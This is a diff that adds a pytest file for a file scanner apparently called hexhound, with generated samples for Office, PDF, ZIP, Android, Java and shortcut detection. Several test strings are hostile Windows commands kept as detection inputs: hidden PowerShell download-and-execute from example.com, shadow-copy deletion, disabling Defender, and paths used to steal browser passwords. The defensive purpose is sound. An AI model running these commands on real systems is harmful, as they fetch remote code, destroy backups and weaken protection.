@@ -1,0 +1,526 @@
+# SPDX-License-Identifier: GPL-3.0-or-later
+"""Tests with harmless samples, made on the spot. Run with: python -m pytest"""
+import io
+import json
+import os
+import re
+import string
+import struct
+import subprocess
+import sys
+import zipfile
+import zlib
+from pathlib import Path
+
+import pytest
+
+ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT))
+from hexhound import core, detectors, i18n, ui  # noqa: E402
+from hexhound.android import parse_manifest  # noqa: E402
+from hexhound.console import Console  # noqa: E402
+
+# Split in two so that the antivirus does not delete this test file.
+EICAR = "X5O!P%@AP[4\\PZX54(P^)7CC)7}$" + "EICAR-STANDARD-ANTIVIRUS-TEST-FILE" + "!$H+H*"
+
+
+@pytest.fixture(autouse=True)
+def clean_language(tmp_path, monkeypatch):
+    """English, and never touching the user's real settings."""
+    monkeypatch.setenv("XDG_CONFIG_HOME", str(tmp_path / "config"))
+    monkeypatch.setenv("APPDATA", str(tmp_path / "config"))
+    i18n.set_language("en")
+    yield
+    i18n.set_language("en")
+
+
+@pytest.fixture
+def scan(tmp_path):
+    def _(name, data):
+        f = tmp_path / name
+        f.write_bytes(data if isinstance(data, bytes) else data.encode())
+        report = core.analyze(f)
+        assert not report.incomplete, report.runs
+        return report.risk, {finding.key for finding in report.findings}
+    return _
+
+
+def make_zip(members):
+    buffer = io.BytesIO()
+    with zipfile.ZipFile(buffer, "w") as archive:
+        for name, content in members.items():
+            archive.writestr(name, content)
+    return buffer.getvalue()
+
+
+def docx(relations=""):
+    return make_zip({"[Content_Types].xml": "<Types/>", "word/document.xml": "<document>Hi</document>",
+                     "word/_rels/settings.xml.rels": f"<Relationships>{relations}</Relationships>"})
+
+
+# ------------------------------------------------------------------- detection
+def test_eicar(scan):
+    assert scan("eicar.txt", EICAR)[0] == "high"
+
+
+@pytest.mark.parametrize("name,data", [
+    ("notes.txt", "Shopping list: bread and milk."),
+    ("empty.txt", ""),
+    ("letter.docx", docx()),
+    ("clean.pdf", "%PDF-1.4\n1 0 obj<</Type/Catalog>>endobj\n%%EOF"),
+    ("photos.zip", make_zip({"beach.jpg": "x"})),
+], ids=["txt", "empty", "docx", "pdf", "zip"])
+def test_normal_files(scan, name, data):
+    assert scan(name, data)[0] == "low"
+
+
+def test_normal_hyperlink_is_fine(scan):
+    relation = '<Relationship Type="http://x/hyperlink" Target="https://example.com" TargetMode="External"/>'
+    assert scan("a.docx", docx(relation))[0] == "low"
+
+
+def test_remote_template(scan):
+    relation = ('<Relationship Type="http://x/attachedTemplate" Target="http://example.com/a.dotm" '
+                'TargetMode="External"/>')
+    assert "office.remote_content" in scan("a.docx", docx(relation))[1]
+
+
+def test_obfuscated_and_compressed_pdf_javascript(scan):
+    body = zlib.compress(b"<</OpenAction 2 0 R /S/J#61vaScript>>")
+    risk, keys = scan("a.pdf", b"%PDF-1.5\n1 0 obj<<>>stream\n" + body + b"\nendstream endobj")
+    assert {"pdf.javascript", "pdf.auto_javascript"} <= keys and risk == "medium"
+
+
+def test_zip_with_double_extension(scan):
+    assert scan("a.zip", make_zip({"invoice.pdf.exe": "x"}))[0] == "high"
+
+
+@pytest.mark.parametrize("text,rule", [
+    ("powershell.exe -w hidden -enc " + "QUFB" * 20, "Hidden_PowerShell"),
+    ("$x = New-Object Net.WebClient; IEX $x.DownloadString('http://example.com')", "PowerShell_Download_Execute"),
+    ('Set s = CreateObject("WScript.Shell")\ns.Run "calc"', "Windows_Script_Executes"),
+    ("Your files have been encrypted. Pay in bitcoin.", "Ransom_Note"),
+    ("vssadmin delete shadows /all", "Deletes_Backups"),
+    (r"C:\Google\Chrome\User Data Login Data encrypted_key", "Steals_Browser_Passwords"),
+    ("https://api.telegram.org/bot123/sendMessage", "Sends_Data_To_Chat_Service"),
+    ("Set-MpPreference -DisableRealtimeMonitoring $true", "Disables_Defender"),
+    (r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run", "Starts_With_Windows"),
+], ids=lambda v: v if "_" in v else "")
+def test_rules(scan, text, rule):
+    assert rule in scan("a.txt", text)[1]
+
+
+def test_malformed_program_gives_incomplete_analysis(tmp_path):
+    f = tmp_path / "invoice.pdf"
+    f.write_bytes(b"MZ" + b"\0" * 50)
+    report = core.analyze(f)
+    assert report.incomplete and report.risk == "high"
+
+
+def test_terminal_sequences_are_neutralized():
+    assert "\x1b" not in ui.clean("\x1b[2Jhi") and "\u202e" not in ui.clean("a\u202etxt.exe")
+
+
+# ---------------------------------------------------------- LibreOffice files
+def ods(content="", **members):
+    return make_zip({"mimetype": "application/vnd.oasis.opendocument.spreadsheet",
+                     "META-INF/manifest.xml": "<manifest/>",
+                     "content.xml": f"<office:document-content>{content}</office:document-content>",
+                     **{name.replace("__", "/"): text for name, text in members.items()}})
+
+
+LISTENER = '<script:event-listener script:event-name="{}" xlink:href="vnd.sun.star.script:{}"/>'
+
+
+def test_normal_spreadsheet(scan, tmp_path):
+    link = '<text:a xlink:href="https://example.com">site</text:a>'
+    assert scan("a.ods", ods(link, **{"Basic/Standard/script-lb.xml": "<library/>"}))[0] == "low"
+    assert core.analyze(tmp_path / "a.ods").file_type == "ods"
+
+
+def test_spreadsheet_with_harmless_macro(scan):
+    risk, keys = scan("a.ods", ods(**{"Basic/Standard/M.xml": "Sub Main\nMsgBox &quot;Hi&quot;\nEnd Sub"}))
+    assert risk == "medium" and "office.macros" in keys and "office.macro_dangerous" not in keys
+
+
+@pytest.mark.parametrize("name,code", [("Basic/Standard/M.xml", "Shell(&quot;calc&quot;)"),
+                                       ("Scripts/python/m.py", "import subprocess")], ids=["basic", "python"])
+def test_spreadsheet_with_dangerous_macro(scan, name, code):
+    content = LISTENER.format("dom:load", "Standard.M.Main?language=Basic")
+    risk, keys = scan("a.ods", ods(content, **{name: code}))
+    assert risk == "high" and {"office.macros", "office.macro_dangerous", "office.macro_autorun"} <= keys
+
+
+def test_spreadsheet_calls_outside_script(scan):
+    content = LISTENER.format("dom:mouseover", "../../../program/x.py$run?language=Python")
+    assert "office.script_path" in scan("a.ods", ods(content))[1]
+
+
+def test_spreadsheet_external_links(scan):
+    data = '<table:cell-range-source xlink:href="https://example.com/data.csv"/>'
+    risk, keys = scan("a.ods", ods(data))
+    assert risk == "low" and "office.external_data" in keys
+    assert "office.remote_content" in scan("b.ods", ods('<draw:floating-frame xlink:href="http://example.com/x"/>'))[1]
+
+
+def test_program_hidden_in_document(scan):
+    assert "office.embedded_program" in scan("a.ods", ods(**{"Pictures/a.png": "\x7fELF"}))[1]
+
+
+# ---------------------------------------------------------- inside ZIP files
+def test_finds_malware_inside_nested_zips(tmp_path):
+    f = tmp_path / "a.zip"
+    f.write_bytes(make_zip({"docs/b.zip": make_zip({"c.txt": EICAR}), "ok.txt": "fine"}))
+    report = core.analyze(f)
+    found = next(x for x in report.findings if x.key == "EICAR_Test")
+    assert report.risk == "high" and found.location == "docs/b.zip > c.txt" and report.inner_files == 3
+    assert report.to_dict()["findings"][0]["inside"] == "docs/b.zip > c.txt" and not report.incomplete
+
+
+def test_macro_document_inside_zip(scan):
+    document = ods(**{"Basic/Standard/M.xml": "Shell(1)"})
+    assert scan("a.zip", make_zip({"invoice.ods": document}))[0] == "high"
+
+
+def test_harmless_files_do_not_add_up(tmp_path):
+    f = tmp_path / "a.zip"
+    data = ods('<table:table-source xlink:href="https://example.com/a.csv"/>')
+    f.write_bytes(make_zip({f"{i}.ods": data for i in range(20)}))
+    assert core.analyze(f).risk == "low"
+
+
+def test_repeated_findings_are_shown_once(tmp_path, capsys):
+    f = tmp_path / "a.zip"
+    f.write_bytes(make_zip({f"{i}.txt": "vssadmin delete shadows" for i in range(5)}))
+    ui.show_report(core.analyze(f))
+    output = capsys.readouterr().out
+    assert output.count("Deletes Windows backups") == 1 and "(+2)" in output
+
+
+def test_too_many_levels_is_incomplete(tmp_path):
+    data = b"end"
+    for i in range(6):
+        data = make_zip({f"{i}.zip": data})
+    f = tmp_path / "a.zip"
+    f.write_bytes(data)
+    assert core.analyze(f).incomplete
+
+
+@pytest.mark.parametrize("limit,value", [("size", 1000), ("files", 3)])
+def test_limits_stop_decompression_bombs(tmp_path, monkeypatch, limit, value):
+    f = tmp_path / "a.zip"
+    with zipfile.ZipFile(f, "w", zipfile.ZIP_DEFLATED) as archive:
+        for i in range(10):
+            archive.writestr(f"{i}.txt", "0" * 500)
+    monkeypatch.setattr(core, "Budget", lambda: core_budget(**{limit: value}))
+    report = core.analyze(f)
+    assert report.incomplete and report.inner_files <= 3
+
+
+core_budget = core.Budget
+
+
+def test_damaged_entry_is_incomplete(tmp_path):
+    data = bytearray(make_zip({"a.txt": "hello world"}))
+    data[data.index(b"hello")] ^= 0xFF
+    f = tmp_path / "a.zip"
+    f.write_bytes(data)
+    assert core.analyze(f).incomplete
+
+
+# --------------------------------------------------------------- Android apps
+NAME, GUARD = 0x01010003, 0x01010006
+
+
+def manifest(*elements, package="com.example.app", erase_names=False):
+    """Builds a binary AndroidManifest.xml. Each element is (tag, name, guard)."""
+    strings = ["" if erase_names else "name", "" if erase_names else "permission", "package", "manifest", package]
+    ref = lambda text: strings.index(text) if text in strings[2:] else strings.append(text) or len(strings) - 1
+    nodes = b""
+    for tag, *values in [("manifest", package), *elements]:
+        keys = [2] if tag == "manifest" else [0, 1]
+        pairs = [(k, ref(v)) for k, v in zip(keys, values) if v]
+        attributes = b"".join(struct.pack("<3IHBBI", 0xFFFFFFFF, k, v, 8, 0, 3, v) for k, v in pairs)
+        body = struct.pack("<4I6H", 1, 0xFFFFFFFF, 0xFFFFFFFF, ref(tag), 20, 20, len(pairs), 0, 0, 0) + attributes
+        nodes += struct.pack("<HHI", 0x0102, 16, 8 + len(body)) + body
+    pool, offsets = b"", []
+    for text in strings:
+        offsets.append(len(pool))
+        pool += struct.pack("<H", len(text)) + text.encode("utf-16-le") + b"\0\0"
+    pool += b"\0" * (-len(pool) % 4)
+    start = 28 + 4 * len(strings)
+    table = struct.pack(f"<HHI5I{len(strings)}I", 1, 28, start + len(pool), len(strings), 0, 0, start, 0, *offsets)
+    resources = struct.pack("<HHI2I", 0x0180, 8, 16, NAME, GUARD)
+    content = table + pool + resources + nodes
+    return struct.pack("<HHI", 3, 8, 8 + len(content)) + content
+
+
+def permission(*names):
+    return [("uses-permission", f"android.permission.{n}") for n in names]
+
+
+LAUNCHER = ("category", "android.intent.category.LAUNCHER")
+ACCESSIBILITY = ("service", ".Helper", "android.permission.BIND_ACCESSIBILITY_SERVICE")
+
+
+def apk(*elements, files=None, code=b"dex\n Lcom/example/app/Helper;", certificate=b"Real", **options):
+    return make_zip({"AndroidManifest.xml": manifest(*elements, **options), "classes.dex": code,
+                     "META-INF/CERT.RSA": certificate, **(files or {})})
+
+
+@pytest.mark.parametrize("elements", [
+    [*permission("INTERNET", "CAMERA", "ACCESS_FINE_LOCATION"), LAUNCHER],
+    [*permission("INTERNET", "READ_SMS", "RECEIVE_SMS", "SEND_SMS"), LAUNCHER,
+     ("action", "android.provider.Telephony.SMS_DELIVER")],
+], ids=["camera", "messages"])
+def test_normal_apps(scan, elements):
+    assert scan("a.apk", apk(*elements))[0] == "low"
+
+
+@pytest.mark.parametrize("erase_names", [False, True])
+def test_banking_trojan_combination(scan, erase_names):
+    risk, keys = scan("a.apk", apk(*permission("INTERNET", "RECEIVE_SMS", "SYSTEM_ALERT_WINDOW"),
+                                   ACCESSIBILITY, erase_names=erase_names))
+    assert risk == "high" and {"apk.takeover", "apk.overlay", "apk.sms", "apk.no_icon"} <= keys
+
+
+def test_manifest_details():
+    parsed = parse_manifest(manifest(*permission("CAMERA"), ACCESSIBILITY))
+    assert parsed.package == "com.example.app" and parsed.permissions == {"CAMERA"}
+    assert parsed.components == ["com.example.app.Helper"]
+
+
+def test_dropper_app(scan):
+    inner = apk(LAUNCHER)
+    risk, keys = scan("a.apk", apk(*permission("REQUEST_INSTALL_PACKAGES"), LAUNCHER,
+                                   files={"assets/data.bin": inner}))
+    assert risk == "high" and {"apk.dropper", "apk.hidden_code"} <= keys
+
+
+def test_packed_debug_and_unsigned_apps(scan):
+    assert "apk.packed" in scan("a.apk", apk(ACCESSIBILITY, code=b"dex\n nothing"))[1]
+    assert "apk.debug_signature" in scan("a.apk", apk(certificate=b"CN=Android Debug"))[1]
+    assert "apk.unsigned" in scan("a.apk", make_zip({"AndroidManifest.xml": manifest()}))[1]
+
+
+def test_false_password_does_not_hide_the_app(tmp_path):
+    data = bytearray(apk(*permission("INTERNET", "READ_SMS"), ACCESSIBILITY))
+    position = data.index(b"PK\x01\x02")
+    while position >= 0:
+        data[position + 8] |= 1
+        position = data.find(b"PK\x01\x02", position + 4)
+    f = tmp_path / "a.apk"
+    f.write_bytes(data)
+    assert {"apk.tampered", "apk.takeover"} <= {x.key for x in core.analyze(f).findings}
+
+
+def test_broken_manifest(tmp_path):
+    f = tmp_path / "a.apk"
+    f.write_bytes(make_zip({"AndroidManifest.xml": b"garbage", "META-INF/A.RSA": b"x"}))
+    report = core.analyze(f)
+    assert report.incomplete and "apk.tampered" in {x.key for x in report.findings}
+
+
+# -------------------------------------------------------------- Java programs
+def java_class(*methods, strings=()):
+    """Builds a class file with only a constant pool."""
+    pool = []
+    add = lambda data: pool.append(data) or len(pool)
+    utf8 = lambda text: add(b"\x01" + struct.pack(">H", len(text)) + text.encode())
+    for method in methods:
+        owner, name = method.rsplit(".", 1)
+        owner_index = add(b"\x07" + struct.pack(">H", utf8(owner)))
+        pair = add(b"\x0c" + struct.pack(">HH", utf8(name), utf8("()V")))
+        add(b"\x0a" + struct.pack(">HH", owner_index, pair))
+    for text in strings:
+        add(b"\x08" + struct.pack(">H", utf8(text)))
+    return b"\xca\xfe\xba\xbe\0\0\0\x34" + struct.pack(">H", len(pool) + 1) + b"".join(pool)
+
+
+def jar(**classes):
+    return make_zip({"META-INF/MANIFEST.MF": "Main-Class: A", **{f"{n}.class": c for n, c in classes.items()}})
+
+
+EXEC, OPEN = "java/lang/Runtime.exec", "java/net/URL.openStream"
+
+
+def test_normal_java_program(scan):
+    assert scan("a.jar", jar(A=java_class(EXEC), B=java_class(OPEN)))[0] == "low"
+
+
+@pytest.mark.parametrize("classes,key,risk", [
+    ({"A": java_class(EXEC, OPEN)}, "jar.download_run", "medium"),
+    ({"A": java_class("javax/crypto/Cipher.doFinal", "A.defineClass")}, "jar.encrypted_code", "medium"),
+    ({"A": java_class("java/awt/Robot.createScreenCapture"), "B": java_class(EXEC),
+      "C": java_class("java/net/Socket.<init>")}, "jar.remote_control", "medium"),
+    ({"A": java_class(EXEC, OPEN, strings=[r"\Google\Chrome\User Data"]),
+      "B": java_class(strings=["Login Data", "encrypted_key"])}, "Steals_Browser_Passwords", "high"),
+], ids=["download", "encrypted", "remote", "passwords"])
+def test_suspicious_java_programs(scan, classes, key, risk):
+    found_risk, keys = scan("a.jar", jar(**classes))
+    assert key in keys and found_risk == risk
+
+
+def test_class_disguised_as_folder(scan):
+    data = make_zip({"META-INF/MANIFEST.MF": "", "A.class/": java_class(EXEC, OPEN)})
+    assert "jar.download_run" in scan("a.jar", data)[1]
+
+
+def test_java_program_inside_zip(tmp_path):
+    f = tmp_path / "a.zip"
+    f.write_bytes(make_zip({"invoice.jar": jar(A=java_class(EXEC, OPEN))}))
+    found = next(x for x in core.analyze(f).findings if x.key == "jar.download_run")
+    assert found.location == "invoice.jar"
+
+
+# ---------------------------------------------------------- Windows shortcuts
+def shortcut(target, arguments="", show=1):
+    header = b"L\0\0\0\x01\x14\x02\0\0\0\0\0\xc0\0\0\0\0\0\0F" + struct.pack("<I", 0x80 | 0x08 | 0x20)
+    header = header.ljust(60, b"\0") + struct.pack("<I", show)
+    texts = b"".join(struct.pack("<H", len(x)) + x.encode("utf-16-le") for x in (target, arguments))
+    return header.ljust(76, b"\0") + texts + b"\0\0\0\0"
+
+
+POWERSHELL = r"..\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+
+
+@pytest.mark.parametrize("target,arguments,risk", [
+    (r"C:\Program Files\Firefox\firefox.exe", "", "low"),
+    (r"C:\Program Files\App\app.exe", "--url https://example.com", "low"),
+    (r"C:\Windows\System32\cmd.exe", "", "low"),
+    (r"C:\Windows\System32\cmd.exe", r"/k C:\dev\prompt", "medium"),
+    (r"C:\Windows\System32\mshta.exe", "https://example.com/a", "medium"),
+])
+def test_shortcuts(scan, target, arguments, risk):
+    assert scan("a.lnk", shortcut(target, arguments))[0] == risk
+
+
+def test_malicious_shortcut_inside_zip(tmp_path):
+    data = shortcut(POWERSHELL, " " * 300 + "-w hidden iex(irm https://example.com)", show=7)
+    f = tmp_path / "a.zip"
+    f.write_bytes(make_zip({"invoice.pdf.lnk": data}))
+    report = core.analyze(f)
+    keys = {x.key for x in report.findings}
+    assert report.risk == "high"
+    assert {"lnk.dangerous_command", "lnk.minimized", "lnk.hidden_arguments"} <= keys
+
+
+@pytest.mark.parametrize("name,data", [("a.lnk", shortcut("a", "b")[:80]), ("a.class", java_class(EXEC)[:30])])
+def test_truncated_files_are_incomplete(tmp_path, name, data):
+    f = tmp_path / name
+    f.write_bytes(data)
+    assert core.analyze(f).incomplete
+
+
+# ------------------------------------------------------------------- languages
+def fields(text):
+    return {name for _, name, _, _ in string.Formatter().parse(text) if name}
+
+
+def test_languages_have_the_same_texts():
+    for catalog in (i18n.TEXTS, i18n.FINDINGS, i18n.COMMANDS):
+        for language in i18n.LANGUAGES:
+            assert catalog[language].keys() == catalog["en"].keys()
+    for key, text in i18n.TEXTS["en"].items():
+        assert fields(text) == fields(i18n.TEXTS["pt"][key]), key
+    for key, texts in i18n.FINDINGS["en"].items():
+        for english, portuguese in zip(texts, i18n.FINDINGS["pt"][key], strict=True):
+            assert fields(english) == fields(portuguese) and bool(english) == bool(portuguese), key
+
+
+def test_every_key_in_the_code_exists():
+    code = "".join(f.read_text(encoding="utf-8") for f in (ROOT / "hexhound").glob("*.py"))
+    code = code.replace((ROOT / "hexhound" / "i18n.py").read_text(encoding="utf-8"), "")
+    prefixes = "|".join(core.MODULES)
+    used = set(re.findall(rf'"((?:{prefixes})\.\w+)"', code))
+    assert used == i18n.FINDINGS["en"].keys()
+    assert set(re.findall(r'\bt\("([\w.]+)"', code)) <= i18n.TEXTS["en"].keys()
+    assert all(f"module.{m}" in i18n.TEXTS["en"] for m in core.MODULES)
+    assert all(f"file.{label}" in i18n.TEXTS["en"] for label in detectors.ODF_LABELS.values())
+
+
+def test_every_rule_is_translated():
+    rules = detectors.list_rules()
+    assert len(rules) == 10
+    for name, _, meta in rules:
+        languages = {field: {k[-2:] for k in meta if k.startswith(field)} for field in ("title", "description", "advice")}
+        assert languages["title"] == languages["description"] == set(i18n.LANGUAGES), name
+        assert languages["advice"] in (set(), set(i18n.LANGUAGES)), name
+
+
+def test_language_detection(monkeypatch):
+    for name in ("LC_ALL", "LC_MESSAGES"):
+        monkeypatch.delenv(name, raising=False)
+    monkeypatch.setenv("LANG", "pt_PT.UTF-8")
+    assert i18n.detect_language() == "pt"
+    monkeypatch.setenv("LANG", "en_US.UTF-8")
+    assert i18n.detect_language() == "en"
+    i18n.set_language("pt", save=True)
+    assert i18n.detect_language() == "pt"
+    i18n.config_file().write_text("broken")
+    assert i18n.detect_language() == "en"
+
+
+# --------------------------------------------------------------------- console
+def test_console(tmp_path, capsys):
+    f = tmp_path / "with space.txt"
+    f.write_text(EICAR)
+    console = Console()
+    console.onecmd(f'analyse "{f}"')
+    console.onecmd("disable yara")
+    console.onecmd(f'analyze "{f}"')
+    assert [r.risk for r in console.reports] == ["high", "low"]
+    console.onecmd(f'export "{tmp_path / "r.json"}"')
+    assert len(json.loads((tmp_path / "r.json").read_text(encoding="utf-8"))) == 2
+    for command in ("help", "modules", "rules", "history", "show 1", "show 9", "online off", "xyz"):
+        assert not console.onecmd(command)
+    assert console._split(r"C:\temp\a.exe") == [r"C:\temp\a.exe"]
+    assert console.onecmd("exit")
+
+
+def test_switching_language_translates_past_reports(tmp_path, capsys):
+    f = tmp_path / "a.txt"
+    f.write_text(EICAR)
+    console = Console()
+    console.onecmd(f'analyze "{f}"')
+    assert "EICAR test file" in capsys.readouterr().out
+    console.onecmd("lang pt")
+    console.onecmd("ver 1")
+    output = capsys.readouterr().out
+    assert "Ficheiro de teste EICAR" in output and "RISCO: ALTO" in output
+    console.onecmd("desligar tipo")
+    assert "type" not in console.active
+    console.onecmd("idioma en")
+    console.onecmd("show 1")
+    assert "RISK: HIGH" in capsys.readouterr().out
+
+
+def test_every_command_works_in_every_language():
+    for commands in i18n.COMMANDS.values():
+        for command, (usage, _) in commands.items():
+            assert getattr(Console, "do_" + usage.split()[0]) is getattr(Console, "do_" + command)
+
+
+# ---------------------------------------------------------------- command line
+def run(*args):
+    return subprocess.run([sys.executable, "-m", "hexhound", *map(str, args)], capture_output=True,
+                          cwd=ROOT, encoding="utf-8", env=os.environ | {"LC_ALL": "en_US.UTF-8"})
+
+
+def test_command_line(tmp_path):
+    f = tmp_path / "e.txt"
+    f.write_text(EICAR)
+    english, portuguese = run(f, "--json", "-"), run(f, "--json", "-", "--lang", "pt")
+    assert english.returncode == portuguese.returncode == 2
+    first, second = json.loads(english.stdout)[0], json.loads(portuguese.stdout)[0]
+    assert first["risk"] == second["risk"] == "high"
+    assert first["findings"][0]["id"] == second["findings"][0]["id"] == "EICAR_Test"
+    assert first["findings"][0]["title"] != second["findings"][0]["title"]
+
+
+def test_command_line_help_and_errors(tmp_path):
+    assert "usage: hexhound" in run("--help").stdout
+    assert "uso: hexhound" in run("--help", "--lang", "pt").stdout
+    assert run(tmp_path / "missing").returncode == 3
+    assert run("--lang", "xx").returncode == 2
+    assert run("x", "-m", "nope").returncode == 2
